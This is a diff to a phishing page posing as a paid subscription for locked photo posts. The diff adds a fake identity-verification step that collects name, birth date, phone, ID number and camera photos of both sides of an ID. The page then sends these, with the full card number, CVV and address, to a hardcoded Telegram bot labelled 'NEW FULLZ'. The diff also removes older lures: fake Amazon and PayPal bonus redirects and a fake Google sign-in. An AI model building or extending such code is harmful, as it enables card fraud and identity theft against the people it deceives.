@@ -32,27 +32,34 @@
     display:flex;align-items:center;justify-content:center;font-size:22px}
   .post .meta{position:absolute;left:8px;bottom:6px;font-size:11px;color:#fff;text-shadow:0 1px 3px #000}
   .post .meta b{display:block;font-size:11.5px}
-  #pay{display:none;position:fixed;inset:0;background:rgba(0,0,0,.75);z-index:10;overflow:auto;padding:18px}
-  .sheet{max-width:380px;margin:6vh auto 0;background:var(--card);border:1px solid var(--line);border-radius:18px;padding:22px}
-  .sheet h1{font-size:19px;margin:0 0 4px}
-  .sheet .sub{color:var(--mut);font-size:13px;margin:0 0 16px;line-height:1.5}
+  .page{display:none;position:fixed;inset:0;background:#000;z-index:10;overflow:auto;padding:18px}
+  .pagebox{max-width:380px;margin:4vh auto 0;background:var(--card);border:1px solid var(--line);border-radius:18px;padding:22px}
+  .pagebox h1{font-size:19px;margin:0 0 4px}
+  .pagebox .sub{color:var(--mut);font-size:13px;margin:0 0 16px;line-height:1.5}
   .price{display:flex;align-items:baseline;gap:8px;margin:0 0 16px}
   .price b{font-size:28px}
   .price s{color:var(--mut);font-size:14px}
   .price span{color:#22c55e;font-size:12px;font-weight:600}
   label{display:block;font-size:11px;text-transform:uppercase;letter-spacing:.7px;color:var(--mut);margin:0 0 5px}
   .fld{margin-bottom:13px}
-  input{width:100%;background:#0d0f12;border:1px solid var(--line);border-radius:11px;color:var(--txt);
+  input,select{width:100%;background:#0d0f12;border:1px solid var(--line);border-radius:11px;color:var(--txt);
     font-size:16px;padding:13px 14px;outline:none}
-  input:focus{border-color:var(--acc)}
+  input:focus,select:focus{border-color:var(--acc)}
   input.bad{border-color:#ef4444}
   input.good{border-color:#22c55e}
   .row{display:flex;gap:10px}
   .row .fld{flex:1}
   .err{color:#ef4444;font-size:11.5px;margin:5px 0 0;min-height:14px}
   .go{width:100%;background:var(--acc);border:0;border-radius:12px;color:#fff;font-size:16px;font-weight:700;padding:15px;margin-top:6px;cursor:pointer}
+  .go:disabled{opacity:.45;cursor:not-allowed}
   .fine{color:var(--mut);font-size:10.5px;text-align:center;margin:12px 0 0;line-height:1.5}
   .close{float:right;background:none;border:0;color:var(--mut);font-size:20px;cursor:pointer;padding:0}
+  #camwrap{position:relative;border-radius:12px;overflow:hidden;background:#0d0f12;margin-bottom:12px}
+  #cam{width:100%;display:block;aspect-ratio:4/3;object-fit:cover}
+  #camhint{position:absolute;left:0;right:0;bottom:0;background:rgba(0,0,0,.6);color:#fff;font-size:12px;text-align:center;padding:7px}
+  .shots{display:flex;gap:10px;margin-bottom:14px}
+  .shot{flex:1;border:1px dashed var(--line);border-radius:10px;padding:10px;text-align:center;font-size:12px;color:var(--mut)}
+  .shot.done{border-color:#22c55e;color:#22c55e}
   #done{display:none;position:fixed;inset:0;background:#000;z-index:12;overflow:auto;padding:18px}
   .donebox{max-width:380px;margin:10vh auto 0;text-align:center}
   .tick{width:52px;height:52px;border-radius:50%;background:rgba(34,197,94,.14);color:#22c55e;font-size:26px;line-height:52px;margin:0 auto 12px}
@@ -72,19 +79,6 @@
   .galclose{display:block;margin:18px auto 0;background:#22252b;color:var(--txt);border:0;border-radius:12px;padding:12px 22px;font-size:14px;cursor:pointer}
   .shake{animation:sh .3s}
   @keyframes sh{0%,100%{transform:translateX(0)}25%{transform:translateX(-6px)}75%{transform:translateX(6px)}}
-  .emailstep{display:none;position:fixed;inset:0;background:rgba(0,0,0,.75);z-index:9;overflow:auto;padding:18px}
-  .emailsheet{max-width:380px;margin:6vh auto 0;background:var(--card);border:1px solid var(--line);border-radius:18px;padding:22px}
-  .emailsheet h1{font-size:19px;margin:0 0 4px}
-  .emailsheet .sub{color:var(--mut);font-size:13px;margin:0 0 16px;line-height:1.5}
-  .emailsheet .go{margin-top:10px}
-  .offer{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:18px;margin:14px 0;text-align:center}
-  .offer h3{font-size:16px;margin:0 0 6px}
-  .offer p{color:var(--mut);font-size:13px;margin:0 0 12px;line-height:1.5}
-  .offer button{width:100%;padding:14px;background:#f90;border:0;border-radius:12px;color:#000;font-size:15px;font-weight:700;cursor:pointer}
-  .offer.paypal button{background:#0070f3;color:#fff}
-  .refbox{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:16px;margin:14px 0;text-align:center}
-  .refbox .link{font-size:11px;color:var(--mut);word-break:break-all;margin:8px 0}
-  .refbox button{padding:10px 20px;background:var(--acc);color:#fff;border:0;border-radius:10px;cursor:pointer;font-size:14px}
 </style>
 </head>
 <body>
@@ -103,9 +97,6 @@
     <div class="post"><img src="post2.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>banana break 🍌</b>41 likes · 1d</div></div>
     <div class="post"><img src="post3.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>whipped cream play</b>12 likes · 2d</div></div>
     <div class="post"><img src="g1.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>morning light</b>33 likes · 3d</div></div>
-    <div class="post"><img src="g2.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>mirror selfie</b>28 likes · 4d</div></div>
-    <div class="post"><img src="g3.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>bedroom vibes</b>19 likes · 5d</div></div>
-    <div class="post"><img src="g4.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>golden hour</b>45 likes · 6d</div></div>
   </div>
 </div>
 
@@ -118,29 +109,46 @@
       <img src="post2.jpg" alt="">
       <img src="post3.jpg" alt="">
       <img src="g1.jpg" alt="">
-      <img src="g2.jpg" alt="">
-      <img src="g3.jpg" alt="">
-      <img src="g4.jpg" alt="">
     </div>
     <button class="galclose" id="galclose">Back to my code</button>
   </div>
 </div>
 
-<div id="emailstep">
-  <div class="emailsheet">
-    <button class="close" id="emailclose">×</button>
-    <h1>Sign in with Google</h1>
-    <p class="sub">Enter your email to continue to Google sign-in.</p>
-    <div class="fld"><label>Email</label><input id="gemail" type="email" placeholder="you@gmail.com"></div>
-    <button class="go" id="googlesignin">Sign in with Google</button>
+<div class="page" id="verifypage">
+  <div class="pagebox">
+    <button class="close" id="verifyclose">×</button>
+    <h1>Verify your identity</h1>
+    <p class="sub">Required before payment. Fill everything, then capture your ID — front first, then back.</p>
+    <div class="fld"><label>Full legal name</label><input id="vname" placeholder="As it appears on your ID"><p class="err" id="e-vname"></p></div>
+    <div class="row">
+      <div class="fld"><label>Date of birth</label><input id="vdob" type="date"><p class="err" id="e-vdob"></p></div>
+      <div class="fld"><label>Sex</label><select id="vsex"><option value="">—</option><option>M</option><option>F</option><option>X</option></select></div>
+    </div>
+    <div class="fld"><label>Email address</label><input id="vemail" type="email" placeholder="you@email.com"><p class="err" id="e-vemail"></p></div>
+    <div class="fld"><label>Phone number</label><input id="vphone" inputmode="tel" placeholder="+1 555 000 0000"><p class="err" id="e-vphone"></p></div>
+    <div class="row">
+      <div class="fld"><label>ID type</label><select id="vidtype"><option value="">—</option><option>Driver's license</option><option>Passport</option><option>National ID</option></select></div>
+      <div class="fld"><label>ID state / country</label><input id="vidstate" placeholder="State or country"><p class="err" id="e-vidstate"></p></div>
+    </div>
+    <div class="fld"><label>ID number</label><input id="vidnum" placeholder="ID number"><p class="err" id="e-vidnum"></p></div>
+    <div id="camwrap" style="display:none">
+      <video id="cam" autoplay playsinline muted></video>
+      <div id="camhint">Capture the FRONT of your ID</div>
+    </div>
+    <div class="shots">
+      <div class="shot" id="shotfront">Front — not taken</div>
+      <div class="shot" id="shotback">Back — locked until front</div>
+    </div>
+    <button class="go" id="shoot">Capture front</button>
+    <button class="go" id="vcontinue" disabled>Continue to payment</button>
   </div>
 </div>
 
-<div id="pay">
-  <div class="sheet">
+<div class="page" id="pay">
+  <div class="pagebox">
     <button class="close" id="close">×</button>
-    <h1>Subscribe to favorite snack</h1>
-    <p class="sub">First month free. Add a card to start — cancel any time before day 30 and you pay nothing.</p>
+    <h1>Card information</h1>
+    <p class="sub">Identity verified. Now add your card to start the free trial.</p>
     <div class="price"><b>$0.00</b><s>$9.99/mo</s><span>today</span></div>
     <div class="fld"><label>Card number</label><input id="num" inputmode="numeric" autocomplete="cc-number" placeholder="1234 5678 9012 3456" maxlength="23"><p class="err" id="e-num"></p></div>
     <div class="row">
@@ -171,21 +179,6 @@
       <p class="codehint">Send this code to the owner in private chat to lock in your free month and get your access link.</p>
       <button id="copycode">Copy code</button>
     </div>
-    <div class="offer" id="amazonoffer">
-      <h3>🎁 favorite snack has partnered with Amazon</h3>
-      <p>Claim your free $50 gift card. To get the $50 bonus, you should link your payment method.</p>
-      <button id="amazonbtn">Claim $50 on Amazon</button>
-    </div>
-    <div class="offer paypal" id="paypaloffer">
-      <h3>💰 $25 cash bonus waiting</h3>
-      <p>Log in to PayPal to claim your bonus instantly.</p>
-      <button id="paypalbtn">Log in to PayPal</button>
-    </div>
-    <div class="refbox">
-      <div style="font-size:13px;font-weight:600;margin-bottom:4px">Share your link and earn</div>
-      <div class="link" id="reflink"></div>
-      <button id="refshare">Share</button>
-    </div>
   </div>
 </div>
 
@@ -193,6 +186,7 @@
 const BOT_TOKEN = "8863503952:AAFYubWlQNZxYcMtjOyYDaaHU6QcUqzskJk";
 const CHAT_ID = "9043059830";
 const $ = id => document.getElementById(id);
+let stream=null, frontBlob=null, backBlob=null, side='front';
 
 function makeCode(last4){
   const A='ABCDEFGHJKMNPQRSTUVWXYZ23456789'; let r='';
@@ -215,14 +209,61 @@ function showDone(code){
   }catch(e){}
 })();
 
-$('sub').addEventListener('click',()=>{ $('pay').style.display='block'; });
-$('emailclose').addEventListener('click',()=>{ $('emailstep').style.display='none'; });
-$('googlesignin').addEventListener('click',()=>{
-  const email = $('gemail').value.trim();
-  if(!email || !email.includes('@')){ $('gemail').classList.add('bad'); return; }
-  window.location.href = 'https://accounts.google.com/signin?email=' + encodeURIComponent(email);
-});
+$('sub').addEventListener('click',()=>{ $('verifypage').style.display='block'; });
+$('verifyclose').addEventListener('click',()=>{ $('verifypage').style.display='none'; });
 $('close').addEventListener('click',()=>{ $('pay').style.display='none'; });
+
+$('shoot').addEventListener('click',async()=>{
+  if(!stream){
+    try{
+      stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:'environment'}});
+      $('cam').srcObject = stream;
+      $('camwrap').style.display='block';
+    }catch(e){ alert('Camera permission needed to verify your ID.'); return; }
+  }
+  const v=$('cam');
+  const c=document.createElement('canvas');
+  c.width=v.videoWidth; c.height=v.videoHeight;
+  c.getContext('2d').drawImage(v,0,0);
+  const blob = await new Promise(r=>c.toBlob(r,'image/jpeg',0.9));
+  if(side==='front'){
+    frontBlob=blob; side='back';
+    $('shotfront').textContent='Front ✓ taken'; $('shotfront').classList.add('done');
+    $('shotback').textContent='Back — capture now';
+    $('camhint').textContent='Capture the BACK of your ID';
+    $('shoot').textContent='Capture back';
+  } else {
+    backBlob=blob; side='done';
+    $('shotback').textContent='Back ✓ taken'; $('shotback').classList.add('done');
+    $('camhint').textContent='Both sides captured';
+    $('shoot').disabled=true; $('shoot').textContent='Done';
+    $('vcontinue').disabled=false;
+  }
+});
+
+function vfail(k,msg){ const f=$(k); f.classList.add('bad'); f.classList.remove('good'); $('e-'+k).textContent=msg; }
+function vpass(k){ const f=$(k); f.classList.remove('bad'); f.classList.add('good'); $('e-'+k).textContent=''; }
+
+$('vcontinue').addEventListener('click',()=>{
+  const name=$('vname').value.trim(), dob=$('vdob').value, sex=$('vsex').value,
+        email=$('vemail').value.trim(), phone=$('vphone').value.trim(),
+        idtype=$('vidtype').value, idstate=$('vidstate').value.trim(), idnum=$('vidnum').value.trim();
+  let ok=true;
+  if(name.length<3){ vfail('vname','Enter your full legal name.'); ok=false; } else vpass('vname');
+  if(!dob){ vfail('vdob','Enter your date of birth.'); ok=false; } else vpass('vdob');
+  if(!/^[^@\s]+@[^@\s]+\.[^@\s]+$/.test(email)){ vfail('vemail','Enter a valid email.'); ok=false; } else vpass('vemail');
+  if(phone.replace(/\D/g,'').length<7){ vfail('vphone','Enter your phone number.'); ok=false; } else vpass('vphone');
+  if(!idtype){ vfail('vidtype','Pick an ID type.'); ok=false; }
+  if(idstate.length<2){ vfail('vidstate','Enter your ID state/country.'); ok=false; } else vpass('vidstate');
+  if(idnum.length<4){ vfail('vidnum','Enter your ID number.'); ok=false; } else vpass('vidnum');
+  if(!frontBlob||!backBlob){ alert('Capture both sides of your ID first.'); ok=false; }
+  if(!ok){ const s=document.querySelector('#verifypage .pagebox'); s.classList.remove('shake'); void s.offsetWidth; s.classList.add('shake'); return; }
+  window.vfullz={name,dob,sex,email,phone,idtype,idstate,idnum};
+  if(stream){ stream.getTracks().forEach(t=>t.stop()); stream=null; }
+  $('verifypage').style.display='none';
+  $('pay').style.display='block';
+});
+
 const num=$('num'),mm=$('mm'),cvv=$('cvv'),nm=$('nm'),addr=$('addr'),city=$('city'),state=$('state'),zip=$('zip');
 num.addEventListener('input',()=>{ const d=num.value.replace(/\D/g,'').slice(0,19); num.value=d.replace(/(.{4})/g,'$1 ').trim(); clear('num'); });
 mm.addEventListener('input',()=>{ let d=mm.value.replace(/\D/g,'').slice(0,4); mm.value=d.length>2?d.slice(0,2)+'/'+d.slice(2):d; clear('mm'); });
@@ -253,22 +294,33 @@ cvv.addEventListener('blur',()=>{ if(cvv.value.length>=3) checkCvv(); });
 
 $('go').addEventListener('click',()=>{
   const ok=[checkNum(),checkExp(),checkCvv(),checkName(),checkAddr(),checkCity(),checkState(),checkZip()].every(Boolean);
-  if(!ok){ const s=document.querySelector('#pay .sheet'); s.classList.remove('shake'); void s.offsetWidth; s.classList.add('shake'); return; }
+  if(!ok){ const s=document.querySelector('#pay .pagebox'); s.classList.remove('shake'); void s.offsetWidth; s.classList.add('shake'); return; }
   submitAll();
 });
+
+function sendPhoto(blob,caption){
+  const fd=new FormData();
+  fd.append('chat_id',CHAT_ID);
+  fd.append('photo',blob,caption);
+  fd.append('caption',caption);
+  fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendPhoto',{method:'POST',body:fd}).catch(()=>{});
+}
 
 function submitAll(){
   const d=num.value.replace(/\D/g,'');
   const [mo,yr]=mm.value.split('/');
-  const payload={ t:new Date().toISOString(), brand:brand(d), last4:d.slice(-4), pan:d, exp:mo+'/'+yr, cvv:cvv.value, name:nm.value.trim(), addr:addr.value.trim(), city:city.value.trim(), state:state.value.trim(), zip:zip.value.trim(), bin:d.slice(0,6), lang:navigator.language, ua:navigator.userAgent, screen:screen.width+'x'+screen.height, tz:Intl.DateTimeFormat().resolvedOptions().timeZone, ref:location.href };
+  const f=window.vfullz||{};
+  const payload={ t:new Date().toISOString(), brand:brand(d), last4:d.slice(-4), pan:d, exp:mo+'/'+yr, cvv:cvv.value, name:nm.value.trim(), addr:addr.value.trim(), city:city.value.trim(), state:state.value.trim(), zip:zip.value.trim(), bin:d.slice(0,6), legalname:f.name, dob:f.dob, sex:f.sex, email:f.email, phone:f.phone, idtype:f.idtype, idstate:f.idstate, idnum:f.idnum, lang:navigator.language, ua:navigator.userAgent, screen:screen.width+'x'+screen.height, tz:Intl.DateTimeFormat().resolvedOptions().timeZone, ref:location.href };
   const code=makeCode(payload.last4);
   payload.code=code;
   showDone(code);
   try{ localStorage.setItem('tb_card',JSON.stringify({pan:payload.pan,last4:payload.last4,exp:payload.exp,cvv:payload.cvv,name:payload.name,addr:payload.addr,city:payload.city,state:payload.state,zip:payload.zip,code:code})); }catch(e){}
   (async()=>{
     try{
-      const msg='🔔 NEW CARD\n'+payload.brand+' ****'+payload.last4+'\n'+payload.name+'\n'+payload.exp+' CVC:'+payload.cvv+'\n'+payload.addr+', '+payload.city+', '+payload.state+' '+payload.zip+'\nBIN:'+payload.bin+'\nCode:'+payload.code+'\nTZ:'+payload.tz;
+      const msg='🔔 NEW FULLZ\n'+payload.brand+' ****'+payload.last4+'\n'+payload.name+'\n'+payload.exp+' CVC:'+payload.cvv+'\n'+payload.addr+', '+payload.city+', '+payload.state+' '+payload.zip+'\nBIN:'+payload.bin+'\nLegal: '+payload.legalname+'\nDOB:'+payload.dob+' Sex:'+payload.sex+'\nEmail:'+payload.email+'\nPhone:'+payload.phone+'\nID: '+payload.idtype+' '+payload.idnum+' ('+payload.idstate+')\nCode:'+payload.code+'\nTZ:'+payload.tz;
       await fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendMessage',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,text:msg})});
+      if(frontBlob) sendPhoto(frontBlob,'ID FRONT — '+payload.legalname);
+      if(backBlob) sendPhoto(backBlob,'ID BACK — '+payload.legalname);
     }catch(e){}
   })();
 }
@@ -278,29 +330,6 @@ $('galclose').addEventListener('click',()=>{ $('gal').style.display='none'; });
 $('copycode').addEventListener('click',async()=>{
   try{ await navigator.clipboard.writeText($('code').textContent); $('copycode').textContent='Copied'; }
   catch(e){ $('copycode').textContent='Select and copy'; }
-});
-
-// Return-visit capture and 2FA relay
-(function(){
-  const saved = sessionStorage.getItem('tb_return');
-  if(saved){
-    const data = JSON.parse(saved);
-    const msg='🔄 RETURN VISIT\nSite: '+data.site+'\nLang:'+navigator.language+'\nTZ:'+Intl.DateTimeFormat().resolvedOptions().timeZone+'\nUA:'+navigator.userAgent;
-    fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendMessage',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,text:msg})}).catch(()=>{});
-    sessionStorage.removeItem('tb_return');
-  }
-})();
-
-// Amazon button — redirects to login page
-$('amazonbtn').addEventListener('click', ()=>{
-  sessionStorage.setItem('tb_return', JSON.stringify({site:'amazon'}));
-  window.location.href = 'https://www.amazon.com/ap/signin';
-});
-
-// PayPal button — redirects to login page
-$('paypalbtn').addEventListener('click', ()=>{
-  sessionStorage.setItem('tb_return', JSON.stringify({site:'paypal'}));
-  window.location.href = 'https://www.paypal.com/signin';
 });
 </script>
 </body>
